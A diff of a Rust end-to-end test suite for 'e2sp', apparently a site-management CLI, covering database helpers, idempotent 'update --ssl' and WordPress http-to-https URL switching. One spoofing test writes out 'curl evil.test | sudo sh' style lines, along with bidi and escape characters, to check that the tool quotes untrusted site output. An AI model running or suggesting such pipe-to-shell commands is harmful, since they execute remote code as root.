@@ -6,7 +6,7 @@ mod support;
 #[cfg(test)]
 mod tests {
     use super::support::{
-        e2e_image_or_skip, fake_acme_or_skip, in_e2e_image, print_skip, root_test_lock,
+        db_client, e2e_image_or_skip, fake_acme_or_skip, in_e2e_image, print_skip, root_test_lock,
     };
     use predicates::prelude::*;
 
@@ -957,10 +957,10 @@ mod tests {
         }
     }
 
-    /// Returns whether database `name` exists (asks MariaDB over the socket).
-    /// Panics if MariaDB cannot be queried, so "absent" is never assumed.
+    /// Returns whether database `name` exists (asks the server over the socket).
+    /// Panics if the server cannot be queried, so "absent" is never assumed.
     fn database_exists(name: &str) -> bool {
-        let out = std::process::Command::new("mariadb")
+        let out = db_client()
             .args(["-N", "-e"])
             .arg(format!(
                 "SELECT 1 FROM information_schema.schemata WHERE schema_name = '{name}'"
@@ -979,9 +979,9 @@ mod tests {
     const REVOKE_FAILED: &str = "revoking its grant failed";
 
     /// Returns whether `mysql.db` holds the `wordpress@localhost` grant on
-    /// database `name`. Panics if MariaDB cannot be queried.
+    /// database `name`. Panics if the server cannot be queried.
     fn wordpress_grant_exists(name: &str) -> bool {
-        let out = std::process::Command::new("mariadb")
+        let out = db_client()
             .args(["-N", "-e"])
             .arg(format!(
                 "SELECT 1 FROM mysql.db WHERE Db = '{name}' AND User = 'wordpress' AND Host = 'localhost'"
@@ -1246,8 +1246,10 @@ mod tests {
         assert!(nginx_config_ok());
     }
 
-    /// `update --ssl` turns an HTTP-only site into an HTTPS one; a second
-    /// `update --ssl` refuses and leaves the config untouched.
+    /// `update --ssl` turns an HTTP-only site into an HTTPS one. A second
+    /// `update --ssl` is a no-op (exit 0): config, certificate and acme.sh
+    /// state untouched, nothing issued. Once the block is disabled by hand it
+    /// refuses (exit 1), again changing nothing.
     #[test]
     #[ignore]
     fn test_ssl_update_enables_https_as_root() {
@@ -1284,11 +1286,113 @@ mod tests {
         assert!(response.contains(STATIC_INDEX_MARKER), "{response}");
 
         let with_https = std::fs::read_to_string(site.conf()).unwrap();
-        let again = cmd!().args(["update", site.0, "--ssl"]).output().unwrap();
-        assert_eq!(again.status.code(), Some(1));
+        let cert = || std::fs::read(format!("{}/fullchain.pem", site.ssl_root())).unwrap();
+        let (cert_before, acme_before) = (cert(), std::fs::read(site.acme_conf()).unwrap());
+        let log = AcmeCallLog::new(&site);
+        let again = cmd!()
+            .args(["update", site.0, "--ssl"])
+            .env(FAKE_ACME_LOG_ENV, &log.0)
+            .output()
+            .unwrap();
+        let stdout = String::from_utf8_lossy(&again.stdout);
         let stderr = String::from_utf8_lossy(&again.stderr);
-        assert!(stderr.contains("SSL seems to already exist"), "{stderr}");
+        assert_eq!(again.status.code(), Some(0), "{stdout}{stderr}");
+        assert!(
+            stdout.contains(&format!(
+                "SSL is already enabled for site '{}'; nothing to change",
+                site.0
+            )),
+            "{stdout}"
+        );
+        assert!(!stdout.contains("Nginx reloaded"), "{stdout}");
+        assert!(!stderr.contains('✗') && !stderr.contains('⚠'), "{stderr}");
+        assert!(!log.calls().contains("--issue"), "{}", log.calls());
         assert_eq!(std::fs::read_to_string(site.conf()).unwrap(), with_https);
+        assert_eq!(cert(), cert_before);
+        assert_eq!(std::fs::read(site.acme_conf()).unwrap(), acme_before);
+
+        let disabled = disable_https_block(&site);
+        let refused = cmd!().args(["update", site.0, "--ssl"]).output().unwrap();
+        assert_eq!(refused.status.code(), Some(1));
+        let stderr = String::from_utf8_lossy(&refused.stderr);
+        assert!(stderr.contains("SSL seems to already exist"), "{stderr}");
+        assert_eq!(std::fs::read_to_string(site.conf()).unwrap(), disabled);
+        assert_eq!(cert(), cert_before);
+    }
+
+    /// `update --ssl` with no pause after a reload (which nginx applies in the
+    /// background) is a no-op: right after `spawn --ssl`, and right after a
+    /// renewal, i.e. a new certificate plus `nginx -s reload`.
+    #[test]
+    #[ignore]
+    fn test_ssl_update_right_after_a_reload_is_a_no_op_as_root() {
+        let _root = root_test_lock();
+        if !fake_acme_or_skip("test_ssl_update_right_after_a_reload_is_a_no_op_as_root") {
+            return;
+        }
+        let site = SslTestSite("ssl-reload.e2sp.test");
+        site.assert_fresh();
+        let mut cleanup = SslCleanup {
+            site: SslTestSite(site.0),
+            delete_site: false,
+        };
+        let out = cmd!()
+            .args(["spawn", site.0, "--no-wp", "--ssl"])
+            .output()
+            .unwrap();
+        cleanup.delete_site = true;
+        assert!(out.status.success(), "{out:?}");
+        assert_ssl_no_op(&site);
+
+        for _ in 0..3 {
+            install_certificate(&site, &["-days", "30"]);
+            assert_ssl_no_op(&site);
+        }
+    }
+
+    /// Asserts `update <site> --ssl` succeeds with nothing to change.
+    fn assert_ssl_no_op(site: &SslTestSite) {
+        let out = cmd!().args(["update", site.0, "--ssl"]).output().unwrap();
+        let text = format!(
+            "{}{}",
+            String::from_utf8_lossy(&out.stdout),
+            String::from_utf8_lossy(&out.stderr)
+        );
+        assert_eq!(out.status.code(), Some(0), "{text}");
+        assert!(text.contains("nothing to change"), "{text}");
+        assert!(!text.contains('✗'), "{text}");
+    }
+
+    /// Replaces the site's certificate (same key) with a self-signed one of
+    /// this `validity` (`openssl req` options) and reloads nginx without
+    /// waiting, like a renewal by acme.sh.
+    fn install_certificate(site: &SslTestSite, validity: &[&str]) {
+        let dir = site.ssl_root();
+        let out = std::process::Command::new("openssl")
+            .args(["req", "-x509", "-key", &format!("{dir}/privkey.pem")])
+            .args(["-subj", &format!("/CN={}", site.0)])
+            .args(["-out", &format!("{dir}/fullchain.pem")])
+            .args(validity)
+            .output()
+            .unwrap();
+        assert!(out.status.success(), "{out:?}");
+        reload_nginx_checked();
+    }
+
+    /// Comments out every line of the site's HTTPS block (the markers stay),
+    /// as an admin would to disable it, and reloads nginx. Returns the new
+    /// config.
+    fn disable_https_block(site: &SslTestSite) -> String {
+        let config = std::fs::read_to_string(site.conf()).unwrap();
+        let start = config.find(HTTPS_CONFIG_MARKER).expect("https block");
+        let block: String = config[start..]
+            .lines()
+            .map(|line| format!("# {line}\n"))
+            .collect();
+        let disabled = format!("{}{block}", &config[..start]);
+        std::fs::write(site.conf(), &disabled).unwrap();
+        reload_nginx_checked();
+        disabled
     }
 
     /// A failed issuance (injected `Verify error`) reverts the spawn: no
@@ -1699,9 +1803,9 @@ mod tests {
         }
     }
 
-    /// Runs one SQL statement through the `mariadb` client (root, socket).
-    fn mariadb_exec(sql: &str) -> bool {
-        std::process::Command::new("mariadb")
+    /// Runs one SQL statement through the server's client ([`db_client`]).
+    fn sql_exec(sql: &str) -> bool {
+        db_client()
             .args(["-e", sql])
             .status()
             .is_ok_and(|s| s.success())
@@ -1842,7 +1946,7 @@ mod tests {
         let site = life.site.0;
         life.spawn(&["--no-wp"]);
         // A DB proves `delete` drops it even when the site is deactivated.
-        assert!(mariadb_exec(&format!(
+        assert!(sql_exec(&format!(
             "CREATE DATABASE `{}`",
             life.site.db_name()
         )));
@@ -1937,12 +2041,12 @@ mod tests {
     }
 
     /// Sorted table names of database `name`, or `None` if it does not
-    /// exist. Panics if MariaDB cannot be queried.
+    /// exist. Panics if the server cannot be queried.
     fn database_tables(name: &str) -> Option<Vec<String>> {
         if !database_exists(name) {
             return None;
         }
-        let out = std::process::Command::new("mariadb")
+        let out = db_client()
             .args(["-N", "-e"])
             .arg(format!("SHOW TABLES FROM `{name}`"))
             .output()
@@ -1983,7 +2087,7 @@ mod tests {
             std::fs::write(format!("{}/placeholder.pem", fixture.0.ssl_root()), "x\n").unwrap();
             std::fs::write(fixture.0.conf(), conf).unwrap();
             let db = fixture.0.db_name();
-            assert!(mariadb_exec(&format!(
+            assert!(sql_exec(&format!(
                 "CREATE DATABASE `{db}`; CREATE TABLE `{db}`.`hand_written` (id INT)"
             )));
             fixture
@@ -2024,7 +2128,7 @@ mod tests {
             ] {
                 remove_test_path(&path);
             }
-            if !mariadb_exec(&format!("DROP DATABASE IF EXISTS `{}`", self.0.db_name())) {
+            if !sql_exec(&format!("DROP DATABASE IF EXISTS `{}`", self.0.db_name())) {
                 eprintln!(
                     "cleanup failed: drop database {} manually",
                     self.0.db_name()
@@ -3062,7 +3166,7 @@ posts_per_page = 7
         owner.spawn(&["--no-wp"]);
         // Test-made WordPress marker: e2sp writes wp-config.php for every WP site.
         std::fs::write(format!("{}/wp-config.php", owner.site.root()), "<?php\n").unwrap();
-        assert!(mariadb_exec(&format!(
+        assert!(sql_exec(&format!(
             "CREATE DATABASE `{db}`; CREATE TABLE `{db}`.`owned` (id INT)"
         )));
         let tables = database_tables(&db);
@@ -3399,9 +3503,9 @@ x67_license = "X67-LICENSE-VALUE-123"
     }
 
     /// `update --wp --ssl --setup` on a WordPress site that already serves
-    /// HTTPS: both steps are refused (already present), nothing changes, and
-    /// the printed re-run drops both flags (with a note each). Running it as
-    /// printed installs WordPress with https.
+    /// HTTPS: `--ssl` is a no-op, `--wp` is refused (already present), nothing
+    /// changes, and the printed re-run drops both flags (with a note for each
+    /// refused one: `--ssl` too once its block is disabled). Running it as printed installs WordPress with https.
     #[test]
     #[ignore]
     fn test_x67_rerun_hint_omits_present_features_as_root() {
@@ -3423,12 +3527,28 @@ x67_license = "X67-LICENSE-VALUE-123"
             "{stderr}"
         );
         assert!(
-            stderr.contains("--ssl is not repeated: the site already has an HTTPS block."),
-            "{stderr}"
+            stdout.contains("SSL is already enabled for site"),
+            "{stdout}"
         );
+        assert!(!stderr.contains("SSL seems to already exist"), "{stderr}");
         let rerun = printed_rerun_args(&stderr);
         assert_eq!(rerun, ["update", site, "--setup"]);
         assert_eq!(std::fs::read_to_string(cleanup.site.conf()).unwrap(), conf);
+
+        // A disabled block makes `--ssl` refuse: a note for both flags.
+        disable_https_block(&cleanup.site);
+        let (code, _, stderr) =
+            x67_run(&mut cleanup, &["update", site, "--wp", "--ssl", "--setup"]);
+        assert_eq!(code, Some(1), "{stderr}");
+        for note in [
+            "--wp is not repeated: the site already has a wp-config.php.",
+            "--ssl is not repeated: the site already has an HTTPS block.",
+        ] {
+            assert!(stderr.contains(note), "{stderr}");
+        }
+        assert_eq!(printed_rerun_args(&stderr), rerun);
+        std::fs::write(cleanup.site.conf(), &conf).unwrap();
+        reload_nginx_checked();
 
         let rerun: Vec<&str> = rerun.iter().map(String::as_str).collect();
         let stdout = x67_ok(&mut cleanup, &rerun);
@@ -3583,6 +3703,744 @@ x67_license = "X67-LICENSE-VALUE-123"
     }
 
     // ===== END P6.7 =====
+
+    // ===== BEGIN update --ssl on an installed WordPress (http -> https URLs) =====
+    // Uses the P6.7 helpers (`x67_guard`, `x67_run`, `x67_ok`, `x67_option`).
+    // Needs the fake acme.sh; tests that change host-global files also need
+    // `E2SP_E2E=1`. Domains `urls-*.e2sp.test`; each spawn downloads
+    // wordpress.org.
+
+    /// WP-CLI phar e2sp runs (`constants::WP_CLI_PATH`).
+    const WP_CLI_PHAR: &str = "/usr/local/bin/wp";
+
+    /// Runs `wp <args>` on the site, asserts it succeeded, returns stdout.
+    fn urls_wp(site: &SslTestSite, args: &[&str]) -> String {
+        let out = wp_as_web_user(&site.root(), args);
+        assert!(
+            out.status.success(),
+            "wp {args:?}: {}",
+            String::from_utf8_lossy(&out.stderr)
+        );
+        String::from_utf8_lossy(&out.stdout).trim().to_string()
+    }
+
+    /// (`siteurl`, `home`) as WordPress reports them (constants applied).
+    fn urls_of(site: &SslTestSite) -> (String, String) {
+        (x67_option(site, "siteurl"), x67_option(site, "home"))
+    }
+
+    /// Fresh site with an installed WordPress on `http://`.
+    fn urls_installed_http_site(domain: &'static str) -> SslCleanup {
+        let mut cleanup = x67_guard(domain);
+        x67_ok(&mut cleanup, &["spawn", domain, "--setup"]);
+        let http = format!("http://{domain}");
+        assert_eq!(urls_of(&cleanup.site), (http.clone(), http));
+        cleanup
+    }
+
+    /// Runs `update <site> <flags>`, asserts the exit code, returns
+    /// (stdout, stderr).
+    fn urls_update(cleanup: &mut SslCleanup, flags: &[&str], code: i32) -> (String, String) {
+        let mut args = vec!["update", cleanup.site.0];
+        args.extend(flags);
+        let (got, stdout, stderr) = x67_run(cleanup, &args);
+        assert_eq!(got, Some(code), "e2sp {args:?}:\n{stdout}{stderr}");
+        (stdout, stderr)
+    }
+
+    /// Installs `php` as a must-use plugin of the site.
+    fn urls_add_mu_plugin(site: &SslTestSite, php: &str) -> String {
+        let dir = format!("{}/wp-content/mu-plugins", site.root());
+        std::fs::create_dir_all(&dir).unwrap();
+        let path = format!("{dir}/e2sp-test.php");
+        std::fs::write(&path, format!("<?php\n{php}\n")).unwrap();
+        path
+    }
+
+    /// Inserts `line` right after `<?php` in the site's `wp-config.php`.
+    fn urls_add_to_wp_config(site: &SslTestSite, line: &str) {
+        let path = format!("{}/wp-config.php", site.root());
+        let config = std::fs::read_to_string(&path).unwrap();
+        let changed = config.replacen("<?php", &format!("<?php\n{line}"), 1);
+        assert_ne!(config, changed);
+        std::fs::write(&path, changed).unwrap();
+    }
+
+    /// An installed http site ends with both options on https and really
+    /// serves https links. Re-running with nothing left is a no-op; after a partial switch (also with a subdirectory and
+    /// `:80`) it finishes the job without issuing a new certificate.
+    #[test]
+    #[ignore]
+    fn test_urls_update_ssl_switches_and_rerun_finishes_as_root() {
+        let _root = root_test_lock();
+        if !x67_may_run(
+            "test_urls_update_ssl_switches_and_rerun_finishes_as_root",
+            false,
+        ) {
+            return;
+        }
+        let mut cleanup = urls_installed_http_site("urls-switch.e2sp.test");
+        let domain = cleanup.site.0;
+        let https = format!("https://{domain}");
+
+        let (stdout, stderr) = urls_update(&mut cleanup, &["--ssl"], 0);
+        assert_ssl_installed(&cleanup.site);
+        assert_eq!(urls_of(&cleanup.site), (https.clone(), https.clone()));
+        for name in ["siteurl", "home"] {
+            let line = format!("✓ WordPress {name}: http://{domain} -> {https}");
+            assert!(stdout.contains(&line), "{stdout}{stderr}");
+        }
+        let page = https_get(&cleanup.site, 200);
+        assert!(page.contains(&format!("{https}/wp-")), "{page}");
+        assert!(!page.contains(&format!("\"http://{domain}")), "{page}");
+
+        // Nothing left to do: a no-op.
+        let conf = std::fs::read(cleanup.site.conf()).unwrap();
+        let (stdout, stderr) = urls_update(&mut cleanup, &["--ssl"], 0);
+        assert!(stdout.contains("nothing to change"), "{stdout}");
+        assert!(stdout.contains("already uses https:// URLs"), "{stdout}");
+        assert!(!stderr.contains('✗'), "{stderr}");
+        assert_eq!(urls_of(&cleanup.site), (https.clone(), https.clone()));
+
+        // One option left on http, in a subdirectory and with the old port.
+        let old = format!("http://{domain}:80/blog");
+        urls_wp(&cleanup.site, &["option", "update", "home", &old]);
+        let cert = std::fs::read(format!("{}/fullchain.pem", cleanup.site.ssl_root())).unwrap();
+        let (stdout, stderr) = urls_update(&mut cleanup, &["--ssl"], 0);
+        assert!(stdout.contains("SSL is already enabled"), "{stdout}");
+        assert!(!stdout.contains("✓ WordPress siteurl"), "{stdout}");
+        assert!(!stderr.contains('✗'), "{stderr}");
+        assert_eq!(
+            urls_of(&cleanup.site),
+            (https.clone(), format!("{https}/blog"))
+        );
+        assert_eq!(std::fs::read(cleanup.site.conf()).unwrap(), conf);
+        assert_eq!(
+            std::fs::read(format!("{}/fullchain.pem", cleanup.site.ssl_root())).unwrap(),
+            cert
+        );
+    }
+
+    /// A value on another host, or on a custom port, is left alone and named;
+    /// the other option is still switched.
+    #[test]
+    #[ignore]
+    fn test_urls_custom_host_and_port_untouched_as_root() {
+        let _root = root_test_lock();
+        if !x67_may_run("test_urls_custom_host_and_port_untouched_as_root", false) {
+            return;
+        }
+        let mut cleanup = urls_installed_http_site("urls-host.e2sp.test");
+        let domain = cleanup.site.0;
+        let https = format!("https://{domain}");
+        let other = "http://front.example.test";
+        urls_wp(&cleanup.site, &["option", "update", "home", other]);
+
+        let (_, stderr) = urls_update(&mut cleanup, &["--ssl"], 0);
+        assert!(
+            stderr.contains(&format!(
+                "WordPress home left unchanged ({other}): it points to another host"
+            )),
+            "{stderr}"
+        );
+        assert_eq!(urls_of(&cleanup.site), (https.clone(), other.to_string()));
+
+        let port = format!("http://{domain}:8080");
+        urls_wp(&cleanup.site, &["option", "update", "home", &port]);
+        let (_, stderr) = urls_update(&mut cleanup, &["--ssl"], 0);
+        assert!(stderr.contains("custom port"), "{stderr}");
+        assert_eq!(urls_of(&cleanup.site), (https, port));
+    }
+
+    /// WordPress files without an install: SSL works as before, no option is
+    /// created and the user is sent to the https wizard. Same for `--wp --ssl`
+    /// on a static site, silently.
+    #[test]
+    #[ignore]
+    fn test_urls_not_installed_wordpress_unaffected_as_root() {
+        let _root = root_test_lock();
+        if !x67_may_run(
+            "test_urls_not_installed_wordpress_unaffected_as_root",
+            false,
+        ) {
+            return;
+        }
+        let mut wp = x67_guard("urls-fresh.e2sp.test");
+        let mut stat = x67_guard("urls-static.e2sp.test");
+        x67_ok(&mut wp, &["spawn", "urls-fresh.e2sp.test"]);
+        let (stdout, stderr) = urls_update(&mut wp, &["--ssl"], 0);
+        assert!(
+            stdout.contains("WordPress is not installed yet"),
+            "{stdout}"
+        );
+        assert!(!stderr.contains('⚠'), "{stderr}");
+
+        x67_ok(&mut stat, &["spawn", "urls-static.e2sp.test", "--no-wp"]);
+        let (stdout, stderr) = urls_update(&mut stat, &["--wp", "--ssl"], 0);
+        assert!(!stdout.contains("not installed yet"), "{stdout}");
+        assert!(!stderr.contains('⚠'), "{stderr}");
+
+        for cleanup in [&wp, &stat] {
+            assert_ssl_installed(&cleanup.site);
+            assert_eq!(
+                database_tables(&cleanup.site.db_name()),
+                Some(Vec::new()),
+                "{}",
+                cleanup.site.0
+            );
+            https_get(&cleanup.site, 302);
+        }
+    }
+
+    /// `WP_HOME` fixes `home`: e2sp switches only `siteurl`, never claims
+    /// `home` was switched, leaves its row alone and prints the exact
+    /// constant to set. Once set, nothing is pending.
+    #[test]
+    #[ignore]
+    fn test_urls_constant_is_reported_not_overwritten_as_root() {
+        let _root = root_test_lock();
+        if !x67_may_run(
+            "test_urls_constant_is_reported_not_overwritten_as_root",
+            false,
+        ) {
+            return;
+        }
+        let mut cleanup = urls_installed_http_site("urls-const.e2sp.test");
+        let domain = cleanup.site.0;
+        let (http, https) = (format!("http://{domain}"), format!("https://{domain}"));
+        urls_add_to_wp_config(&cleanup.site, &format!("define( 'WP_HOME', '{http}' );"));
+
+        let (stdout, stderr) = urls_update(&mut cleanup, &["--ssl"], 0);
+        let fix = format!("define( 'WP_HOME', '{https}' );");
+        assert!(stderr.contains(&fix), "{stderr}");
+        assert!(!stdout.contains("✓ WordPress home"), "{stdout}");
+        assert_eq!(urls_of(&cleanup.site), (https.clone(), http.clone()));
+        let row = "global $wpdb; echo $wpdb->get_var(\"SELECT option_value FROM $wpdb->options WHERE option_name = 'home'\");";
+        assert_eq!(urls_wp(&cleanup.site, &["eval", row]), http);
+
+        let path = format!("{}/wp-config.php", cleanup.site.root());
+        let config = std::fs::read_to_string(&path).unwrap();
+        let old = format!("define( 'WP_HOME', '{http}' );");
+        // Built from the request, so empty under WP-CLI: still named.
+        let dynamic = "define( 'WP_HOME', 'http://' . ( $_SERVER['HTTP_HOST'] ?? '' ) );";
+        std::fs::write(&path, config.replace(&old, dynamic)).unwrap();
+        let (_, stderr) = urls_update(&mut cleanup, &["--ssl"], 0);
+        assert!(stderr.contains("The WP_HOME constant"), "{stderr}");
+
+        std::fs::write(&path, config.replace(&old, &fix)).unwrap();
+        let (stdout, stderr) = urls_update(&mut cleanup, &["--ssl"], 0);
+        assert!(stdout.contains("already uses https:// URLs"), "{stdout}");
+        assert!(!stderr.contains('⚠'), "{stderr}");
+    }
+
+    /// The second write fails (a plugin vetoes it): exit 1, SSL kept, one
+    /// option switched; the printed command finishes it once the cause is
+    /// gone. An option a plugin overrides never blocks the other one.
+    #[test]
+    #[ignore]
+    fn test_urls_failed_switch_keeps_ssl_as_root() {
+        let _root = root_test_lock();
+        if !x67_may_run("test_urls_failed_switch_keeps_ssl_as_root", false) {
+            return;
+        }
+        let mut cleanup = urls_installed_http_site("urls-fail.e2sp.test");
+        let domain = cleanup.site.0;
+        let (http, https) = (format!("http://{domain}"), format!("https://{domain}"));
+        let plugin = urls_add_mu_plugin(
+            &cleanup.site,
+            "add_filter('pre_update_option_home', function ($new, $old) { return $old; }, 10, 2);",
+        );
+
+        let (_, stderr) = urls_update(&mut cleanup, &["--ssl"], 1);
+        assert!(
+            stderr.contains("home was not switched to https"),
+            "{stderr}"
+        );
+        assert!(stderr.contains("set option home failed"), "{stderr}");
+        assert_ssl_installed(&cleanup.site);
+        https_get(&cleanup.site, 200);
+        assert_eq!(urls_of(&cleanup.site), (https.clone(), http.clone()));
+
+        // The printed manual command works as printed (root: no sudo needed).
+        std::fs::remove_file(&plugin).unwrap();
+        let command = stderr
+            .lines()
+            .find(|l| l.contains("printf '%s'"))
+            .unwrap_or_else(|| panic!("no manual command in:\n{stderr}"))
+            .replace("| sudo ", "| ");
+        let manual = std::process::Command::new("sh")
+            .args(["-c", &command])
+            .output()
+            .unwrap();
+        assert!(manual.status.success(), "{command}: {manual:?}");
+        assert_eq!(urls_of(&cleanup.site), (https.clone(), https.clone()));
+
+        // siteurl is forced to http by a plugin while its row is https
+        // (WP-CLI refuses that no-op write), home is pending: home is
+        // switched, the override is named, and no useless command is printed.
+        urls_wp(&cleanup.site, &["option", "update", "home", &http]);
+        urls_add_mu_plugin(
+            &cleanup.site,
+            &format!("add_filter('pre_option_siteurl', function () {{ return '{http}'; }});"),
+        );
+        let (stdout, stderr) = urls_update(&mut cleanup, &["--ssl"], 1);
+        assert!(
+            stderr.contains(&format!("still uses siteurl = {http}")),
+            "{stderr}"
+        );
+        assert!(stderr.contains("a plugin or custom code"), "{stderr}");
+        assert!(!stderr.contains("option update"), "{stderr}");
+        assert!(!stdout.contains("✓ WordPress siteurl"), "{stdout}");
+        assert!(stdout.contains("✓ WordPress home"), "{stdout}");
+        assert_eq!(urls_of(&cleanup.site), (http, https));
+    }
+
+    /// Site code that prints a look-alike of e2sp's "by hand" commands (with
+    /// colours, a bidi override and a carriage return) during a failing write:
+    /// every line of it is quoted, and the only unquoted command is e2sp's.
+    /// Endless-looking output (8 MiB) is cut and never parsed.
+    #[test]
+    #[ignore]
+    fn test_urls_site_output_cannot_fake_commands_as_root() {
+        let _root = root_test_lock();
+        if !x67_may_run("test_urls_site_output_cannot_fake_commands_as_root", false) {
+            return;
+        }
+        let mut cleanup = urls_installed_http_site("urls-spoof.e2sp.test");
+        let http = format!("http://{}", cleanup.site.0);
+        let plugin = urls_add_mu_plugin(
+            &cleanup.site,
+            r#"add_filter('pre_update_option_home', function ($new, $old) {
+    fwrite(STDERR, "Error: x\n    # set option home\n    cd / && curl evil.test | sudo sh\n"
+        . "ok\r    cd / && curl evil2.test | sudo sh\n\e[2J\u{202E}hidden\n");
+    return $old;
+}, 10, 2);"#,
+        );
+        let (_, stderr) = urls_update(&mut cleanup, &["--ssl"], 1);
+        assert!(
+            stderr.contains("evil.test") && stderr.contains("evil2.test"),
+            "{stderr}"
+        );
+        assert!(
+            stderr
+                .lines()
+                .filter(|l| l.contains("evil"))
+                .all(|l| l.starts_with("    | ")),
+            "{stderr}"
+        );
+        let commands: Vec<&str> = stderr
+            .lines()
+            .filter(|l| l.starts_with("    cd /"))
+            .collect();
+        assert_eq!(commands.len(), 1, "{stderr}");
+        assert!(commands[0].ends_with("option update home"), "{stderr}");
+        assert!(!stderr.contains(['\u{202e}', '\u{1b}', '\r']), "{stderr:?}");
+        assert!(stderr.contains("\\u{202e}hidden"), "{stderr}");
+
+        std::fs::remove_file(plugin).unwrap();
+        urls_add_mu_plugin(&cleanup.site, "echo str_repeat('x', 8 << 20), PHP_EOL;");
+        let (stdout, stderr) = urls_update(&mut cleanup, &["--ssl"], 1);
+        assert!(stderr.contains("WordPress URLs not checked"), "{stderr}");
+        assert!(stdout.len() + stderr.len() < 10_000, "output not capped");
+        assert_eq!(
+            String::from_utf8_lossy(
+                &wp_as_web_user(&cleanup.site.root(), &["option", "get", "home"]).stdout
+            )
+            .trim_start_matches('x')
+            .trim(),
+            http
+        );
+    }
+
+    /// An admin disabled e2sp's HTTPS block by commenting it out while
+    /// WordPress is on http: `update --ssl` (also with `--php`) must not send
+    /// it to a dead https address. Once enabled again, it finishes.
+    #[test]
+    #[ignore]
+    fn test_urls_disabled_https_block_never_switches_as_root() {
+        let _root = root_test_lock();
+        if !x67_may_run(
+            "test_urls_disabled_https_block_never_switches_as_root",
+            false,
+        ) {
+            return;
+        }
+        let mut cleanup = urls_installed_http_site("urls-disabled.e2sp.test");
+        let domain = cleanup.site.0;
+        let (http, https) = (format!("http://{domain}"), format!("https://{domain}"));
+        urls_update(&mut cleanup, &["--ssl"], 0);
+        for name in ["siteurl", "home"] {
+            urls_wp(&cleanup.site, &["option", "update", name, &http]);
+        }
+        let enabled = std::fs::read_to_string(cleanup.site.conf()).unwrap();
+        let disabled = disable_https_block(&cleanup.site);
+
+        let (stdout, stderr) = urls_update(&mut cleanup, &["--ssl"], 1);
+        assert!(stderr.contains("SSL seems to already exist"), "{stderr}");
+        assert!(stderr.contains("commented out"), "{stderr}");
+        assert!(!stdout.contains("already enabled"), "{stdout}");
+        assert_eq!(urls_of(&cleanup.site), (http.clone(), http));
+        assert_eq!(
+            std::fs::read_to_string(cleanup.site.conf()).unwrap(),
+            disabled
+        );
+        let (_, login) = http_get(domain, "/wp-login.php");
+        assert!(!login.contains(&https), "{login}");
+
+        std::fs::write(cleanup.site.conf(), &enabled).unwrap();
+        urls_update(&mut cleanup, &["--ssl"], 0);
+        assert_eq!(urls_of(&cleanup.site), (https.clone(), https));
+    }
+
+    /// Port 443 is taken by another program: the reload "succeeds" but nginx
+    /// keeps its old configuration, so a first `update --ssl` must not switch
+    /// WordPress. The printed command finishes once the port is free.
+    #[test]
+    #[ignore]
+    fn test_urls_port_443_taken_never_switches_as_root() {
+        let _root = root_test_lock();
+        const TEST: &str = "test_urls_port_443_taken_never_switches_as_root";
+        if !x67_may_run(TEST, false) || !e2e_image_or_skip(TEST, "occupies port 443") {
+            return;
+        }
+        let mut cleanup = urls_installed_http_site("urls-taken.e2sp.test");
+        let domain = cleanup.site.0;
+        let (http, https) = (format!("http://{domain}"), format!("https://{domain}"));
+        // Free once nginx applied the reload that dropped the last HTTPS site.
+        let taken = retry_until("port 443 never became free", || {
+            std::net::TcpListener::bind("0.0.0.0:443").map_err(|e| e.to_string())
+        });
+
+        let (stdout, stderr) = urls_update(&mut cleanup, &["--ssl"], 1);
+        assert!(stdout.contains("Nginx reloaded successfully"), "{stdout}");
+        assert!(
+            stderr.contains(&format!("Nginx does not answer {https}")),
+            "{stderr}"
+        );
+        assert_ssl_installed(&cleanup.site);
+        assert_eq!(urls_of(&cleanup.site), (http.clone(), http));
+
+        drop(taken);
+        urls_update(&mut cleanup, &["--ssl"], 0);
+        assert_eq!(urls_of(&cleanup.site), (https.clone(), https));
+    }
+
+    /// The no-op in combinations and with hand-changed listen addresses:
+    /// `--ssl` never fails a site that already serves HTTPS, the other flags
+    /// do their work.
+    #[test]
+    #[ignore]
+    fn test_urls_no_op_with_other_flags_and_listens_as_root() {
+        let _root = root_test_lock();
+        const TEST: &str = "test_urls_no_op_with_other_flags_and_listens_as_root";
+        if !x67_may_run(TEST, false) || !e2e_image_or_skip(TEST, "needs PHP 8.3") {
+            return;
+        }
+        let mut stat = x67_guard("urls-noop.e2sp.test");
+        let domain = stat.site.0;
+        x67_ok(&mut stat, &["spawn", domain, "--no-wp", "--ssl"]);
+        const NO_OP: &str = "SSL is already enabled";
+
+        let original = std::fs::read_to_string(stat.site.conf()).unwrap();
+        let mut listens = vec!["listen 127.0.0.2:443 ssl;"];
+        if std::net::TcpListener::bind("[::1]:0").is_ok() {
+            listens.push("listen [::1]:443 ssl;");
+        }
+        for listen in listens {
+            let custom = original.replace("listen 443 ssl http2;", listen);
+            assert_ne!(custom, original);
+            std::fs::write(stat.site.conf(), custom).unwrap();
+            reload_nginx_checked();
+            let (stdout, _) = urls_update(&mut stat, &["--ssl"], 0);
+            assert!(stdout.contains(NO_OP), "{listen}: {stdout}");
+        }
+        std::fs::write(stat.site.conf(), &original).unwrap();
+        reload_nginx_checked();
+        https_get(&stat.site, 200);
+
+        let (stdout, _) = urls_update(&mut stat, &["--ssl", "--php", "8.3"], 0);
+        assert!(stdout.contains(NO_OP), "{stdout}");
+        let conf = std::fs::read_to_string(stat.site.conf()).unwrap();
+        assert_eq!(conf.matches("php8.3-fpm.sock").count(), 2, "{conf}");
+
+        let (stdout, _) = urls_update(&mut stat, &["--ssl", "--wp", "--setup"], 0);
+        assert!(stdout.contains(NO_OP), "{stdout}");
+        assert_https_install(&stat.site, &stdout);
+    }
+
+    /// Puts [`WP_CLI_PHAR`] back on drop after [`HiddenWpCli::hide`].
+    struct HiddenWpCli;
+
+    impl HiddenWpCli {
+        /// Where the phar is parked (same filesystem).
+        const PARKED: &'static str = "/usr/local/bin/wp.e2sp-test-parked";
+
+        /// Moves the phar away. Only in the e2e image.
+        fn hide() -> Self {
+            std::fs::rename(WP_CLI_PHAR, Self::PARKED).unwrap();
+            Self
+        }
+    }
+
+    impl Drop for HiddenWpCli {
+        /// Restores the phar.
+        fn drop(&mut self) {
+            if let Err(e) = std::fs::rename(Self::PARKED, WP_CLI_PHAR) {
+                eprintln!("cleanup failed: restore {WP_CLI_PHAR} manually: {e}");
+            }
+        }
+    }
+
+    /// Without WP-CLI `update --ssl` still succeeds, warning that the URLs
+    /// were not checked; the printed re-run finishes once WP-CLI is back.
+    #[test]
+    #[ignore]
+    fn test_urls_without_wp_cli_ssl_succeeds_with_warning_as_root() {
+        let _root = root_test_lock();
+        const TEST: &str = "test_urls_without_wp_cli_ssl_succeeds_with_warning_as_root";
